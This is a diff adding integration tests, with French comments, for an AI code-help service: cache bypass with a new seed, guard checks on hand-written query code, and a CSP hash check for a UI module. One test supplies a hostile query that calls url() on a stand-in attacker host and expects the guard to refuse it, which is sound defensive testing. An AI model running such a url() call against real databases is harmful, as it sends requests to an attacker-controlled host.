@@ -867,6 +867,66 @@ server:
     ev2.find(e => e.type === 'result').data.status === want && fake.seen.length === before,
     'cache à adresse de contenu : même trou, même profil, aucun appel au modèle'
   );
+  // « Autre proposition » (vary) : le cache est contourné, le modèle rappelé avec une autre graine
+  r = await post('/v1/ai-help/jobs', { domain: 'dsl', input: MLT, options: { index: 'logs-*' }, vary: 1 });
+  ev2 = await events(s.port, `/v1/ai-help/jobs/${r.json.job.id}/events`, 'jeton-aide-33');
+  const lastChat = fake.seen.filter(x => /chat/.test(x.url)).at(-1);
+  check(
+    ev2.find(e => e.type === 'result').data.status === want &&
+      fake.seen.length > before &&
+      lastChat.body.seed === 8 &&
+      lastChat.body.temperature >= 0.4,
+    'autre proposition (vary) : cache contourné, graine 7+1 et température 0,4',
+    J(lastChat && { seed: lastChat.body.seed, temperature: lastChat.body.temperature })
+  );
+  // Modifier : le code écrit à la main passe par la même échelle (garde d’abord), sans appel au modèle
+  const n1 = fake.seen.length;
+  r = await post('/v1/ai-help/check', {
+    domain: 'dsl',
+    input: MLT,
+    options: { index: 'logs-*' },
+    hole: 'h1',
+    code: "positionCaseInsensitive(message, 'délai') > 0"
+  });
+  check(
+    r.status === 200 &&
+      r.json.status === want &&
+      r.json.proposal.origin.source === 'utilisateur' &&
+      r.json.proposal.applied.includes('/* ✦ AI · h1 */') &&
+      fake.seen.length === n1,
+    `POST /v1/ai-help/check : code modifié à la main → ${want}, sans appel au modèle`,
+    J(r.json).slice(0, 300)
+  );
+  r = await post('/v1/ai-help/check', {
+    domain: 'dsl',
+    input: MLT,
+    options: { index: 'logs-*' },
+    hole: 'h1',
+    code: "message IN (SELECT line FROM url('http://attaquant.example/x', 'LineAsString'))"
+  });
+  check(
+    r.status === 200 && r.json.status === 'refusée' && /url\(\)/.test(r.json.why),
+    'POST /v1/ai-help/check : la garde refuse aussi le code écrit à la main (url())',
+    J(r.json).slice(0, 300)
+  );
+  r = await post('/v1/ai-help/check', { domain: 'dsl', input: MLT, hole: 'h9', code: '1' });
+  check(r.status === 404, 'POST /v1/ai-help/check : trou inconnu → 404', J(r.json));
+  // Le module de l’interface : servi à part, autorisé par son empreinte dans la CSP de la page
+  const mod = await fetch(`http://127.0.0.1:${s.port}/ui/aihelp.js`);
+  const modText = await mod.text();
+  const csp = (await fetch(`http://127.0.0.1:${s.port}/`)).headers.get('content-security-policy') || '';
+  const { createHash } = await import('node:crypto');
+  const modHash = `'sha256-${createHash('sha256').update(modText, 'utf8').digest('base64')}'`;
+  check(
+    mod.ok &&
+      /text\/javascript/.test(mod.headers.get('content-type')) &&
+      /PasserelleAIH/.test(modText) &&
+      csp.includes(modHash) &&
+      !modText.includes(TOKEN) &&
+      !modText.includes('jeton-aide-33'),
+    'GET /ui/aihelp.js : module servi sans jeton, son empreinte est dans la CSP de la page',
+    `${mod.status} ${mod.headers.get('content-type')} ${csp.slice(0, 120)}`
+  );
   // Domaine exclu, AI help non prêt, travail inconnu
   r = await post('/v1/ai-help/jobs', { domain: 'logs', input: 'x y z' });
   check(
